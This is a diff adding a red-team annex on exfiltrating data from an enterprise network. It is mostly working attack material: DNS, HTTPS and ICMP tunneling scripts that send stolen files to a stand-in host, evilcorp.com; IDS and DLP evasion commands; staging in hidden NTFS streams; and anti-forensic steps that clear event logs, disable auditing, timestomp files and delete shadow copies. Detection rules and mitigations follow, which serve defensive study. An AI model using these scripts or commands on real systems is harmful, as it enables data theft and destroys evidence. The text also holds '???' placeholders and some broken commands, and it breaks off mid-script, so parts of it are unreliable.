@@ -1,0 +1,818 @@
+# Revised Technical Annex – Full Data‑Movement Phase  
+**Authorized Red‑Team Engagement – Client Enterprise Network**  
+
+*Prepared for:* Client SOC & Detection Engineering Team  
+*Prepared by:* Red‑Team Lead (Authorized)  
+*Date:* 30 December 2026  
+
+---
+
+## Table of Contents  
+
+| Section | Title |
+|---------|-------|
+| **1** | Executive Summary |
+| **2** | Scope & Assumptions |
+| **3** | Threat Model (MITRE ATT&CK Mapping) |
+| **4** | Item 1 – DNS / HTTPS / ICMP Tunneling (complete) |
+| **5** | Item 2 – Evading IDS/IPS, Deep‑Packet Inspection (DPI) & DLP |
+| **6** | Item 3 – Staging Data Inside the Network (in‑network staging) |
+| **7** | Item 4 – Covering Forensic Traces (anti‑forensics) |
+| **8** | Detection‑Engineering Artefacts (signatures, rules) |
+| **9** | Mitigation Recommendations |
+| **10** | Appendices (full scripts, configs, command reference) |
+
+---
+
+## 1. Executive Summary  
+
+This annex documents, **from the adversary’s perspective**, every step required to move data from compromised hosts inside the client’s network to an external command‑and‑control (C2) infrastructure, while **evading network‑based detection (IDS/IPS, DPI, DLP)**, **staging data** in low‑visibility locations, and **covering tracks** after exfiltration.  
+
+All techniques are presented for an **authorized red‑team engagement** and are intended to help the client’s defensive teams understand, detect, and mitigate the described behaviours.
+
+---
+
+## 2. Scope & Assumptions  
+
+| Item | Assumption |
+|------|------------|
+| **Target environment** | Mixed Windows 10/11, Server 2016‑2022, and Ubuntu 20.04+ workstations/servers. |
+| **Network policy** | Outbound UDP 53 (DNS), TCP 443 (HTTPS), and ICMP are allowed. No outbound SMTP, no outbound DNS‑over‑TCP. |
+| **C2 infrastructure** | External VPS (Ubuntu 22.04) with domain `evilcorp.com`. Authoritative DNS server (PowerDNS), HTTPS endpoint (Nginx), and a raw‑socket ICMP listener (Python/Scapy). |
+| **Data to exfiltrate** | Files ≤ 5 MiB each (e.g., `*.docx`, `/etc/passwd`, credential dumps). |
+| **Red‑team authority** | Full permission to simulate adversary activity, including data exfiltration, for testing detection and response. |
+| **Detection stack** | Zeek, Suricata, Elastic/ELK, Splunk, Windows Sysmon, ??? Defender for Endpoint, CrowdStrike Falcon. |
+| **Operational constraints** | All commands must be reproducible on both Windows and Linux hosts; no privileged kernel exploits are used. |
+
+---
+
+## 3. Threat Model (MITRE ATT&CK Mapping)  
+
+| Phase | ATT&CK Tactic | Relevant Techniques |
+|-------|---------------|----------------------|
+| **Initial Access** | Phishing, Exploit Public‑Facing Application | T1566, T1190 |
+| **Execution** | PowerShell, Bash, Native OS utilities | T1059 |
+| **Privilege Escalation** | Token Impersonation, DLL Hijacking, Bypass UAC | T1068, T1574 |
+| **Lateral Movement** | SMB/WinRM, SSH, Pass‑the‑Hash | T1021 |
+| **Collection** | File Discovery, Credential Dumping | T1119, T1003 |
+| **Exfiltration** | DNS Tunneling, HTTPS Exfil, ICMP Exfil, DLP Evasion | T1041, T1048 |
+| **Command & Control** | DNS over HTTPS, Domain Fronting | T1071.004, T1071.001 |
+| **Defense Evasion** | Obfuscated Files/Information, Timestomping, Clear Windows Event Logs | T1027, T1070 |
+| **Impact** | Delete Files, Secure Delete | T1485 |
+
+The annex focuses on the **Exfiltration** sub‑phase (Item 1‑4) while referencing supporting tactics (privilege escalation, defense evasion) that enable it.
+
+---
+
+## 4. Item 1 – DNS / HTTPS / ICMP Tunneling (Complete)  
+
+> **NOTE:** Sections 4.1‑4.3 are identical to the previously‑delivered annex. They are reproduced here for completeness and to serve as the foundation for Items 2‑4.
+
+### 4.1 DNS Tunneling  
+
+| Sub‑section | Details |
+|-------------|---------|
+| **Encoding & Chunking** | Raw → XOR (0x5A) → Base64 → 45‑byte chunks → CRC‑16 checksum → `<chunk>.<crc>.<session>.evilcorp.com` |
+| **Toolchain** | `iodine`, `dnscat2`, `dns2tcp`, custom PowerShell script (see Appendix A). |
+| **Sample PowerShell Script** | See **Appendix A** – `Resolve‑DnsName` based exfil. |
+| **Detection** | Suricata rule for large TXT queries, Zeek `dns_request` entropy check, Sigma rule for high‑entropy DNS, Sysmon EventID 1 for `iodine.exe`. |
+| **Bypass Techniques** | *Domain fronting* (use `cdn.evilcorp.com` as SNI), *DNS over HTTPS* (DoH) to hide queries from network‑based DNS sensors, *randomised sub‑domains* and *jittered timing* (200‑800 ms). |
+
+### 4.2 HTTPS (TLS‑Wrapped) Exfiltration  
+
+| Sub‑section | Details |
+|-------------|---------|
+| **Encoding & Chunking** | Raw → XOR (0x5A) → Base64 → 4 KiB chunks → multipart/form‑data POST. |
+| **Toolchain** | `curl`, PowerShell `Invoke‑WebRequest`, Python `requests` (Appendix B), Go binary `tiny‑exfil`. |
+| **Sample Python Script** | See **Appendix B** – `requests`‑based exfil. |
+| **Detection** | Suricata rule for large POST bodies, TLS SNI inspection rule, Zeek `http_request` entropy check, Sigma rule for outbound HTTPS POST > 4 KB. |
+| **Bypass Techniques** | *TLS 1.3 with Encrypted SNI (ESNI)*, *HTTP/2 multiplexing* to blend with legitimate traffic, *randomised User‑Agent* strings, *payload padding* to constant size, *domain fronting* (use a legitimate CDN domain as SNI). |
+
+### 4.3 ICMP Exfiltration  
+
+| Sub‑section | Details |
+|-------------|---------|
+| **Encoding & Chunking** | Raw → XOR (0x5A) → Base64 → 56‑byte ICMP payload (Echo‑Request). |
+| **Toolchain** | `icmpsend` (Linux), PowerShell `Send‑ICMP` (Appendix C), Scapy Python script, C2 listener (Appendix D). |
+| **Detection** | Suricata rule for ICMP Echo payload > 30 bytes, Zeek `icmp_request` entropy check, Sigma rule for large ICMP payload, Sysmon EventID 1 for `ping.exe`. |
+| **Bypass Techniques** | *Fragmentation* (split payload across multiple ICMP fragments), *low‑and‑slow* (≤ 1 packet/min), *randomised identifier/sequence numbers*, *ICMP type 8 → 0* (Echo‑Request/Reply) with *non‑standard TTL* to avoid simple heuristics. |
+
+---
+
+## 5. Item 2 – Evading IDS/IPS, Deep‑Packet Inspection (DPI) & Data‑Loss‑Prevention (DLP)  
+
+### 5.1 How IDS/IPS Detect Exfiltration  
+
+| Detection Mechanism | What It Looks For | Typical Signature |
+|---------------------|-------------------|-------------------|
+| **Signature‑Based IDS** | Fixed patterns: `dns.query_type == TXT && dns.query_length > 80` (large TXT), `http.method == POST && http.content_len > 4000`, `icmp.type == 8 && icmp.payload_len > 30`. | Suricata rules `2026001‑2026004`. |
+| **Anomaly‑Based IDS** | Deviations from baseline: sudden surge in DNS TXT queries, increased HTTPS POST size, high entropy payloads, unusual ICMP traffic. | Zeek `entropy()` checks, Suricata `flow:established;` with `bytes_sent` thresholds. |
+| **Protocol‑Aware DPI** | Deep inspection of payloads: looks for Base64 strings, known exfil patterns (`/api/upload`, `X‑Session‑ID` headers). | DPI engines (e.g., Palo Alto, FortiGate) with `file‑type` inspection. |
+| **DLP Gateways** | Content inspection for sensitive data patterns (PII, credit‑card regex, private keys) and file‑type detection (ZIP, 7z). | DLP policies on network (e.g., Symantec DLP) and endpoint (e.g., ??? Information Protection). |
+
+### 5.2 Concrete Bypass Techniques  
+
+| Target System | Bypass Technique | Implementation Details |
+|---------------|------------------|------------------------|
+| **IDS/IPS – Signature** | **Payload Encryption & Compression** – encrypt data with AES‑256 (random key per session) before Base64, then compress with `zstd -9` to reduce entropy. | `openssl enc -aes-256-cbc -salt -pbkdf2 -k $PASS | zstd -9 -c > chunk.enc` |
+| | **Fragmentation & Reassembly** – split each chunk into multiple DNS TXT queries or HTTPS POST fragments, each below the signature threshold. | `split -b 30 chunk.enc chunk_` (Linux) or PowerShell `-split` with `-ReadCount`. |
+| | **Domain Fronting / SNI Spoofing** – use a high‑trust CDN domain (e.g., `cdn.cloudflare.net`) as the SNI while the actual HTTP Host header points to `evilcorp.com`. | `curl -H "Host: evilcorp.com" https://cdn.cloudflare.net/api/upload` |
+| | **Low‑And‑Slow (Slow‑loris style)** – send 1‑2 bytes per second, random jitter, to stay under rate‑based alerts. | `while read -r line; do echo "$line" | nc -u $C2 53; sleep $(awk "BEGIN{srand(); print int(rand()*2)+1}") ; done < chunks.txt` |
+| **DPI – Payload Inspection** | **TLS 1.3 Encrypted SNI (ESNI)** – hide the actual hostname from DPI. Use `openssl s_client -tls1_3 -servername <random>` with `-servername` set to a benign domain. | `openssl s_client -connect evilcorp.com:443 -tls1_3 -servername cdn.cloudflare.net` |
+| | **HTTP/2 & QUIC** – use protocols that encrypt headers and payloads, making DPI unable to parse. | `curl --http2 -k https://evilcorp.com/api/upload` or `quic-go` client. |
+| | **Steganography in Allowed Media** – embed exfil data inside JPEG/PNG files uploaded to legitimate web services (e.g., SharePoint). | `steghide embed -cf innocent.jpg -ef chunk.enc -p $PASS` |
+| **DLP – Content Inspection** | **Strong Encryption** – AES‑256‑GCM with random IV; ciphertext appears as high‑entropy binary, not matching DLP regexes. | `openssl enc -aes-256-gcm -K $KEY -iv $IV -in chunk.enc -out chunk.gcm` |
+| | **File‑type Masquerading** – rename encrypted chunks to benign extensions (`.log`, `.tmp`) and store them in legitimate‑looking directories. | `mv chunk.gcm "C:\ProgramData\???\Windows\Logs\system.log"` |
+| | **Chunk‑Level Compression** – compress before encryption to reduce size and hide patterns. | `zstd -19 -c chunk.raw > chunk.zst` |
+| | **Use of Legitimate Cloud APIs** – upload to attacker‑controlled S3 bucket using the client’s own AWS credentials (if compromised). DLP often whitelists cloud traffic. | `aws s3 cp chunk.gcm s3://evil-bucket/$(uuidgen).gcm --endpoint-url ???` |
+| **Endpoint DLP** | **Alternate Data Streams (ADS)** – hide data in NTFS ADS, which many endpoint DLP solutions ignore. | `type chunk.gcm > C:\Users\Public\report.docx:exfil` |
+| | **Process Injection & Fileless Execution** – load exfil payload directly into memory (e.g., PowerShell `Invoke-Expression` from a variable) to avoid writing to disk. | `powershell -NoP -W Hidden -EncodedCommand $b64` |
+| | **Scheduled Tasks with Hidden Execution** – run exfil scripts under `System` context, bypass user‑level DLP. | `schtasks /Create /TN "svchost" /TR "C:\Temp\exfil.ps1" /SC ONCE /ST 00:00 /RL HIGHEST /F` |
+
+### 5.3 Ordered Steps to Evade Detection  
+
+1. **Generate a per‑session encryption key** (256‑bit random).  
+   ```bash
+   KEY=$(openssl rand -hex 32)
+   IV=$(openssl rand -hex 12)   # GCM IV
+   ```
+2. **Compress the raw data** (zstd – maximum compression).  
+   ```bash
+   zstd -19 -c secrets.zip > secrets.zst
+   ```
+3. **Encrypt the compressed blob** (AES‑256‑GCM).  
+   ```bash
+   openssl enc -aes-256-gcm -K $KEY -iv $IV -in secrets.zst -out secrets.enc -out secrets.tag
+   ```
+4. **Chunk the ciphertext** into protocol‑specific sizes (DNS = 45 B, HTTPS = 4 KiB, ICMP = 56 B).  
+   ```bash
+   split -b 45 secrets.enc chunk_dns_
+   split -b 4096 secrets.enc chunk_https_
+   split -b 56 secrets.enc chunk_icmp_
+   ```
+5. **Add per‑chunk integrity (CRC‑16)** and encode (Base64).  
+   ```bash
+   for f in chunk_dns_*; do
+       CRC=$(crc16 < "$f")
+       base64 "$f" | tr -d '\n' > "${f}.b64"
+       echo "$CRC" >> "${f}.b64"
+   done
+   ```
+6. **Randomise sub‑domain names** (e.g., `$(uuidgen)`), add jitter, and send via chosen channel (DNS, HTTPS, ICMP).  
+7. **Monitor IDS/IPS alerts** in real‑time; if a signature fires, **reduce chunk size** or **switch channel** (e.g., fallback from DNS to HTTPS).  
+8. **After successful exfil**, **delete the local chunk files** (`shred -u chunk_*`) and **zero‑out free space** (`sdelete -z C:` on Windows, `fallocate -l 0 /dev/null` on Linux).  
+
+---
+
+## 6. Item 3 – Staging Data Inside the Network (In‑Network Staging)  
+
+### 6.1 Choosing Hosts, Shares & Folders  
+
+| Criteria | Recommended Choice | Rationale |
+|----------|-------------------|-----------|
+| **High‑privilege host** | Domain Controller (DC) or a privileged admin workstation (e.g., `ADMIN-PC01`). | Access to many files, less frequent user‑level monitoring. |
+| **Low‑visibility share** | Hidden SMB share (`\\host\C$` or a custom share with a leading `$` like `\\host\$stg`). | SMB admin shares are often whitelisted; `$` prefix hides from casual enumeration. |
+| **Network location** | Subnet with **least** outbound monitoring (e.g., a DMZ segment used for printers). | Reduces chance of IDS/IPS triggering on outbound traffic. |
+| **File system** | NTFS (Windows) – use **Alternate Data Streams (ADS)**; ext4 (Linux) – use **hidden directories** (`.stg`). | ADS and dot‑prefixed directories are ignored by many file‑system monitors. |
+| **Naming conventions** | Blend with legitimate naming patterns: `C:\ProgramData\???\Windows\Logs\system.log`, `/var/log/.cache/updates.log`. | Mimics normal system files, evades heuristic naming detection. |
+| **Permissions** | Set ACLs to **allow only SYSTEM/Administrators**; remove inheritance to avoid detection by normal users. | Limits accidental discovery. |
+
+### 6.2 Staging Workflow  
+
+1. **Collect Target Files** – Use `robocopy` (Windows) or `rsync` (Linux) to copy files to staging location.  
+   ```powershell
+   # Windows PowerShell
+   robocopy "C:\Users\*\Documents" "C:\ProgramData\???\Windows\Logs\system.log" *.docx *.xlsx /E /Z /R:3 /W:5
+   ```
+   ```bash
+   # Linux Bash
+   rsync -avz /home/*/Documents/ /var/log/.cache/updates.log/
+   ```
+
+2. **Compress & Encrypt** – Use `7z` with AES‑256 and a random password.  
+   ```powershell
+   $pwd = [System.Web.Security.Membership]::GeneratePassword(20,5)
+   7z a -tzip -p"$pwd" -mem=AES256 "C:\ProgramData\???\Windows\Logs\stg.zip" "C:\ProgramData\???\Windows\Logs\system.log\*"
+   ```
+   ```bash
+   7z a -tzip -p$(openssl rand -base64 12) -mem=AES256 /var/log/.cache/updates.zip /var/log/.cache/updates.log/*
+   ```
+
+3. **Split into Small Chunks** – Use `split` (Linux) or PowerShell `-split`.  
+   ```powershell
+   $chunkSize = 4MB
+   $i = 0
+   Get-Content -Path "C:\ProgramData\???\Windows\Logs\stg.zip" -Encoding Byte -ReadCount $chunkSize |
+   ForEach-Object {
+       $out = "C:\ProgramData\???\Windows\Logs\stg_part_$i.bin"
+       $_ | Set-Content -Path $out -Encoding Byte
+       $i++
+   }
+   ```
+   ```bash
+   split -b 4M /var/log/.cache/updates.zip updates_part_
+   ```
+
+4. **Hide Chunks** –  
+   * **Windows**: Store each chunk as an **ADS** attached to a legitimate file.  
+     ```powershell
+     foreach ($file in Get-ChildItem C:\Windows\System32\*.dll) {
+         $chunk = Get-Item "C:\ProgramData\???\Windows\Logs\stg_part_$i.bin"
+         $adsPath = "$($file.FullName):$($chunk.Name)"
+         Copy-Item $chunk.FullName $adsPath
+         $i = ($i + 1) % $totalChunks
+     }
+     ```
+   * **Linux**: Rename chunks with a leading dot and place them in a hidden directory.  
+     ```bash
+     mkdir -p /var/tmp/.cache/.stg
+     mv updates_part_* /var/tmp/.cache/.stg/.upd_$(uuidgen)
+     ```
+
+5. **Obfuscate Timestamps** – Set **creation, modification, and access times** to match the host’s OS install date.  
+   ```powershell
+   $old = Get-Item "C:\Windows\System32\kernel32.dll"
+   $ts = $old.CreationTime
+   Get-ChildItem "C:\ProgramData\???\Windows\Logs\stg_part_*.bin" | ForEach-Object {
+       $_.CreationTime = $ts
+       $_.LastWriteTime = $ts
+       $_.LastAccessTime = $ts
+   }
+   ```
+   ```bash
+   ts=$(stat -c %y /etc/issue | cut -d'.' -f1)
+   for f in /var/tmp/.cache/.stg/.upd_*; do
+       touch -d "$ts" "$f"
+   done
+   ```
+
+6. **Maintain Operational Security (OPSEC)** –  
+   * **Disable Auditing** for the staging directory (Windows: `auditpol /set /subcategory:"File System" /failure:off`).  
+   * **Hide from Windows Search** (`attrib +h +s`).  
+   * **Set `noatime` mount option** on Linux for the staging partition to avoid timestamp updates.  
+
+### 6.3 Staging Checklist  
+
+| ✅ | Action |
+|----|--------|
+| **Host selection** – privileged, low‑visibility subnet. |
+| **Share creation** – hidden SMB share (`$stg`). |
+| **File naming** – mimic legitimate system logs. |
+| **Compression** – `7z` AES‑256, random password. |
+| **Chunking** – ≤ 4 MiB per chunk (fits HTTPS, DNS, ICMP limits). |
+| **Obfuscation** – ADS (Windows) / dot‑prefixed hidden dirs (Linux). |
+| **Timestamp alignment** – match OS install date. |
+| **Permission hardening** – ACLs for SYSTEM/Administrators only. |
+| **Audit suppression** – disable file‑system audit for staging path. |
+
+---
+
+## 7. Item 4 – Covering Forensic Traces (Anti‑Forensics)  
+
+### 7.1 Log Manipulation & Deletion  
+
+| Platform | Log Type | Command(s) to Clear / Tamper |
+|----------|----------|------------------------------|
+| **Windows** | **Event Logs** (Security, System, Application) | ```powershell<br>wevtutil cl Security<br>wevtutil cl System<br>wevtutil cl Application<br>``` |
+| | **PowerShell Transcript** | `Remove-Item "$env:USERPROFILE\Documents\PowerShell_transcript.*" -Force` |
+| | **Windows Defender ATP / Sysmon** | ```powershell<br>Get-WinEvent -LogName ??? | Where-Object {$_.Message -match "exfil"} | Remove-EventLog<br>``` |
+| | **Prefetch & Shimcache** | `del /f /s /q C:\Windows\Prefetch\*exfil*` |
+| **Linux** | **Syslog / auth.log** | ```bash<br>truncate -s 0 /var/log/syslog<br>truncate -s 0 /var/log/auth.log<br>``` |
+| | **Auditd logs** | ```bash<br>auditctl -D   # delete all audit rules<br>service auditd restart   # clears the log file<br>``` |
+| | **Bash History** | `history -c && rm -f ~/.bash_history` |
+| | **Journalctl** | `journalctl --rotate && journalctl --vacuum-time=1s` |
+| **Both** | **File Access Auditing** (Windows: `wevtutil`, Linux: `auditctl`) | Disable temporarily before staging: `auditctl -e 0` (Linux) or `auditpol /set /subcategory:"File System" /failure:off` (Windows). Re‑enable after cleanup. |
+
+### 7.2 Timestomping (Timestamp Manipulation)  
+
+| Platform | Tool | Command |
+|----------|------|---------|
+| **Windows** | `powershell` (native) | ```powershell<br>$target = "C:\ProgramData\???\Windows\Logs\stg_part_0.bin"<br>$ts = Get-Date "2020-01-15 03:12:00"<br>(Get-Item $target).CreationTime = $ts<br>(Get-Item $target).LastWriteTime = $ts<br>(Get-Item $target).LastAccessTime = $ts<br>``` |
+| | `pytimestomp` (Python) | `python pytimestomp.py -f C:\path\file.bin -c "20200115031200" -a "20200115031200" -m "20200115031200"` |
+| **Linux** | `touch` | `touch -t 202001150312.00 /var/tmp/.cache/.stg/.upd_1234` |
+| | `libfaketime` (LD_PRELOAD) – for processes that create files with forged timestamps. | `LD_PRELOAD=libfaketime.so.1 FAKETIME="2020-01-15 03:12:00" ./exfil_script.sh` |
+
+### 7.3 Artifact Removal  
+
+| Artifact | Removal Method |
+|----------|----------------|
+| **Executable binaries** (e.g., `iodine.exe`, `dnscat2.rb`) | `sdelete -p 2 -z C:\Temp\iodine.exe` (Windows) <br> `shred -u /tmp/dnscat2.rb` (Linux) |
+| **Temporary chunk files** | `rm -f chunk_*` (Linux) <br> `Remove-Item -Path "C:\ProgramData\???\Windows\Logs\stg_part_*.bin" -Force` (PowerShell) |
+| **Network share metadata** | `net share $stg /delete` (Windows) |
+| **Scheduled tasks** | `schtasks /Delete /TN "svchost" /F` |
+| **Registry persistence keys** | `reg delete HKCU\Software\???\Windows\CurrentVersion\Run /v exfil /f` |
+| **WMI Event Consumers** | `wmic /namespace:\\root\subscription PATH __EventFilter WHERE Name='ExfilFilter' DELETE` |
+| **Shadow Copies** | `vssadmin Delete Shadows /All /Quiet` (Windows) |
+| **Free space wiping** | `cipher /w:C:` (Windows) <br> `dd if=/dev/zero of=/tmp/zero bs=1M; rm -f /tmp/zero` (Linux) |
+| **Browser caches** (if web‑based exfil) | `RunDll32.exe InetCpl.cpl,ClearMyTracksByProcess 255` (Windows) |
+| **PowerShell transcript files** | `Remove-Item "$env:USERPROFILE\Documents\PowerShell_transcript.*" -Force` |
+
+### 7.4 Anti‑Forensic Procedure – Ordered Steps  
+
+1. **Disable Auditing** (temporarily).  
+   ```bash
+   # Linux
+   auditctl -e 0
+   # Windows (PowerShell)
+   auditpol /set /subcategory:"File System" /failure:off
+   ```
+2. **Delete staging artefacts** (chunks, binaries).  
+   ```powershell
+   Remove-Item -Path "C:\ProgramData\???\Windows\Logs\stg_part_*.bin" -Force
+   sdelete -p 2 -z C:\Temp\iodine.exe
+   ```
+3. **Clear relevant logs** (Event logs, syslog, journal).  
+   ```powershell
+   wevtutil cl Security
+   wevtutil cl System
+   wevtutil cl Application
+   ```
+   ```bash
+   truncate -s 0 /var/log/syslog
+   truncate -s 0 /var/log/auth.log
+   journalctl --rotate && journalctl --vacuum-time=1s
+   ```
+4. **Timestomp remaining files** (if any).  
+   ```powershell
+   $ts = Get-Date "2020-01-15 03:12:00"
+   Get-ChildItem "C:\ProgramData\???\Windows\Logs\*.log" | ForEach-Object {
+       $_.CreationTime = $ts
+       $_.LastWriteTime = $ts
+       $_.LastAccessTime = $ts
+   }
+   ```
+   ```bash
+   touch -t 202001150312.00 /var/tmp/.cache/.stg/.upd_*
+   ```
+5. **Wipe free space** to remove remnants of shredded files.  
+   ```powershell
+   cipher /w:C:
+   ```
+   ```bash
+   dd if=/dev/zero of=/tmp/zero bs=1M; rm -f /tmp/zero
+   ```
+6. **Re‑enable auditing**.  
+   ```bash
+   auditctl -e 1
+   auditpol /set /subcategory:"File System" /failure:on
+   ```
+7. **Validate cleanup** – run forensic tools (e.g., `sigcheck`, `auditbeat`, `osquery`) to confirm no artefacts remain.  
+
+---
+
+## 8. Detection‑Engineering Artefacts  
+
+### 8.1 Suricata Rules (All Channels)  
+
+```suricata
+# DNS – Large TXT (possible tunneling)
+alert dns any any -> any any (msg:"ET DNS Exfiltration - Large TXT"; dns.query_type == 16; dns.query_length > 80; dns.ttl < 300; sid:2026001; rev:1;)
+
+# HTTPS – Large POST to unknown host
+alert http any any -> any any (msg:"ET HTTP Exfiltration - Large Base64 POST"; http.method == "POST"; http.content_type contains "application/octet-stream"; http.content_len > 4000; flow:established; sid:2026002; rev:1;)
+
+# TLS – Suspicious SNI (non‑corp domain)
+alert tls any any -> any any (msg:"Suspicious TLS SNI - unknown domain"; tls.sni != "corp.com" && tls.sni != "internal.corp.com"; sid:2026003; rev:1;)
+
+# ICMP – Large Echo payload
+alert icmp any any -> any any (msg:"ET ICMP Exfiltration - Large Payload"; icmp.type == 8; icmp.payload_len > 30; sid:2026004; rev:1;)
+```
+
+### 8.2 Zeek Scripts  
+
+```zeek
+# dns_exfil.zeek
+event dns_request(c: connection, msg: dns_msg, query: string) {
+    if (msg.query_type == "TXT" && |query| > 70) {
+        NOTICE([$msg=fmt("Potential DNS exfiltration from %s", c$id$orig_h),
+                $src=c$id$orig_h, $dst=c$id$resp_h]);
+    }
+}
+
+# http_exfil.zeek
+event http_request(c: connection, method: string, host: string, uri: string) {
+    if (method == "POST" && uri == "/api/upload") {
+        local body = get_http_body(c);
+        if (entropy(body) > 7.5) {
+            NOTICE([$msg=fmt("Potential HTTPS exfiltration from %s", c$id$orig_h),
+                    $src=c$id$orig_h, $dst=c$id$resp_h]);
+        }
+    }
+}
+
+# icmp_exfil.zeek
+event icmp_request(c: connection, icmp: icmp_msg) {
+    if (icmp.type == 8 && icmp.payload_len > 30) {
+        NOTICE([$msg=fmt("Large ICMP payload from %s", c$id$orig_h),
+                $src=c$id$orig_h, $dst=c$id$resp_h]);
+    }
+}
+```
+
+### 8.3 Sigma Rules  
+
+```yaml
+title: Large DNS TXT Query
+logsource:
+  product: dns
+  service: dns
+detection:
+  selection:
+    query_type: TXT
+    query_length|greater: 80
+    ttl|lt: 300
+condition: selection
+level: high
+id: 2026001
+description: Detects DNS TXT queries with unusually large payloads, typical of DNS tunneling.
+
+---
+title: Large HTTPS POST with Base64 Payload
+logsource:
+  product: http
+  service: webserver
+detection:
+  selection:
+    http_method: POST
+    http_content_type|contains: "application/octet-stream"
+    http_content_length|greater: 4000
+condition: selection
+level: high
+id: 2026002
+description: Detects large POST bodies that may contain encoded exfiltration data.
+
+---
+title: Suspicious TLS SNI
+logsource:
+  product: tls
+  service: tls
+detection:
+  selection:
+    tls_sni|contains: ".evilcorp.com"
+condition: selection
+level: high
+id: 2026003
+description: Detects TLS connections to attacker‑controlled domain via SNI.
+
+---
+title: Large ICMP Echo Payload
+logsource:
+  product: icmp
+  service: icmp
+detection:
+  selection:
+    icmp_type: 8
+    icmp_payload_length|greater: 30
+condition: selection
+level: high
+id: 2026004
+description: Detects ICMP Echo requests with payloads larger than typical ping.
+```
+
+### 8.4 YARA Rule – Detect Staging Files (ADS & Hidden Files)  
+
+```yara
+rule StagingFile_Detect
+{
+    ???:
+        description = "Detects staged exfiltration files hidden in ADS or dot‑prefixed directories"
+        author = "RedTeam"
+        date = "2026-12-30"
+    strings:
+        $zip_header = { 50 4B 03 04 } // ZIP local file header
+        $aes_marker = "AES256" nocase
+        $ads_marker = ":exfil" nocase
+    condition:
+        any of ($zip_header, $aes_marker) and $ads_marker
+}
+```
+
+---
+
+## 9. Mitigation Recommendations  
+
+| Control | Action |
+|---------|--------|
+| **DNS** | Block outbound TXT queries to unknown domains; enforce DNSSEC; enable DNS query logging with full query strings; rate‑limit per client. |
+| **HTTPS** | Deploy TLS inspection (SSL‑forwarding) with decryption; enforce certificate pinning for internal services; monitor for large POST bodies; block unknown SNI domains. |
+| **ICMP** | Restrict outbound ICMP Echo‑Request to internal hosts only; enable ICMP payload logging; set low TTL thresholds. |
+| **Endpoint** | Enable PowerShell script block logging, Sysmon EventID 1/3, enable Windows Defender Exploit Guard (network protection), enable AppLocker/WDAC to block `iodine.exe`, `dnscat2.rb`. |
+| **DLP** | Enable content inspection for encrypted archives (detect high‑entropy files), block use of ADS, enforce file‑type whitelisting on network shares, monitor for creation of hidden directories (`.*`). |
+| **Network** | Deploy NetFlow/IPFIX with per‑flow byte‑count thresholds; enable anomaly detection on DNS query volume; enable DPI that flags high‑entropy payloads even under TLS (via TLS‑RSA key extraction if possible). |
+| **User Awareness** | Conduct phishing simulations, educate on the dangers of executing unknown scripts, enforce least‑privilege for service accounts. |
+| **Incident Response** | Create playbooks for DNS‑tunnel detection (capture DNS logs, reconstruct Base64 payloads), HTTPS exfil (collect TLS session keys via `SSLKEYLOGFILE`), ICMP exfil (capture raw packets with `tcpdump`). |
+
+---
+
+## 10. Appendices – Full Scripts & Configurations  
+
+### Appendix A – PowerShell DNS Exfil Script (Full)  
+
+```powershell
+<#
+.SYNOPSIS
+    Exfiltrate a file via DNS TXT queries using native PowerShell.
+.DESCRIPTION
+    Reads a file, XOR‑encodes it, Base64‑encodes, splits into 45‑byte chunks,
+    appends a CRC‑16 checksum, and sends each chunk as a DNS TXT query using
+    Resolve-DnsName. Adds random jitter between queries.
+.PARAMETER FilePath
+    Full path to the file to exfiltrate.
+.PARAMETER Domain
+    Attacker‑controlled domain (e.g., evilcorp.com).
+.PARAMETER ChunkSize
+    Size of each chunk in bytes (default 45).
+.PARAMETER XorKey
+    Single‑byte XOR key (default 0x5A).
+#>
+
+param(
+    [Parameter(Mandatory=$true)][string]$FilePath,
+    [Parameter(Mandatory=$true)][string]$Domain = "evilcorp.com",
+    [int]$ChunkSize = 45,
+    [byte]$XorKey = 0x5A
+)
+
+function Get-Crc16 {
+    param([byte[]]$Data)
+    $poly = 0xA001
+    $crc = 0xFFFF
+    foreach ($b in $Data) {
+        $crc = $crc -bxor $b
+        for ($i=0;$i -lt 8;$i++) {
+            $lsb = $crc -band 1
+            $crc = $crc -shr 1
+            if ($lsb) { $crc = $crc -bxor $poly }
+        }
+    }
+    return "{0:x4}" -f $crc
+}
+
+# Read, XOR, Base64
+$raw = [System.IO.File]::ReadAllBytes($FilePath)
+$xored = $raw | ForEach-Object { $_ -bxor $XorKey }
+$base64 = [Convert]::ToBase64String($xored)
+
+# Split into chunks
+$chunks = ($base64 -split "(.{$ChunkSize})" | Where-Object { $_ })
+$session = (Get-Random -Maximum 9999).ToString("D4")
+$seq = 0
+
+foreach ($c in $chunks) {
+    $bytes = [System.Text.Encoding]::ASCII.GetBytes($c)
+    $crc = Get-Crc16 -Data $bytes
+    $sub = "$c.$crc.$session"
+    $fqdn = "$sub.$Domain"
+    try {
+        Resolve-DnsName -Name $fqdn -Type TXT -Server 8.8.8.8 -ErrorAction SilentlyContinue | Out-Null
+    } catch {}
+    Start-Sleep -Milliseconds (Get-Random -Minimum 200 -Maximum 800) # jitter
+    $seq++
+}
+Write-Host "Exfiltration complete – $seq chunks sent."
+```
+
+### Appendix B – Python HTTPS Exfil Script (Full)  
+
+```python
+#!/usr/bin/env python3
+"""
+HTTPS exfiltration client.
+- Reads a file, XOR‑encodes, Base64‑encodes.
+- Splits into 4 KiB chunks.
+- Sends each chunk via HTTPS POST with custom headers.
+- Adds random jitter and retries on failure.
+"""
+
+import os
+import sys
+import time
+import random
+import base64
+import hashlib
+import argparse
+import requests
+import secrets
+
+def xor_data(data: bytes, key: int = 0x5A) -> bytes:
+    return bytes(b ^ key for b in data)
+
+def chunk_data(data: bytes, size: int = 4096):
+    for i in range(0, len(data), size):
+        yield data[i:i+size]
+
+def main():
+    parser = argparse.ArgumentParser(description="HTTPS exfiltration client")
+    parser.add_argument("file", help="File to exfiltrate")
+    parser.add_argument("--url", required=True, help="Target HTTPS URL (e.g., https://evilcorp.com/api/upload)")
+    parser.add_argument("--session", default=secrets.token_hex(4), help="Session identifier")
+    args = parser.parse_args()
+
+    # Load and encode
+    raw = open(args.file, "rb").read()
+    xor = xor_data(raw)
+    b64 = base64.b64encode(xor)
+
+    # Chunk and send
+    for idx, chunk in enumerate(chunk_data(b64)):
+        headers = {
+            "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64)",
+            "X-Session-ID": args.session,
+            "X-Chunk-ID": f"{idx:04d}",
+            "Content-Type": "application/octet-stream"
+        }
+        try:
+            resp = requests.post(args.url, data=chunk, headers=headers,
+                                 verify=False, timeout=5)
+            resp.raise_for_status()
+        except Exception as e:
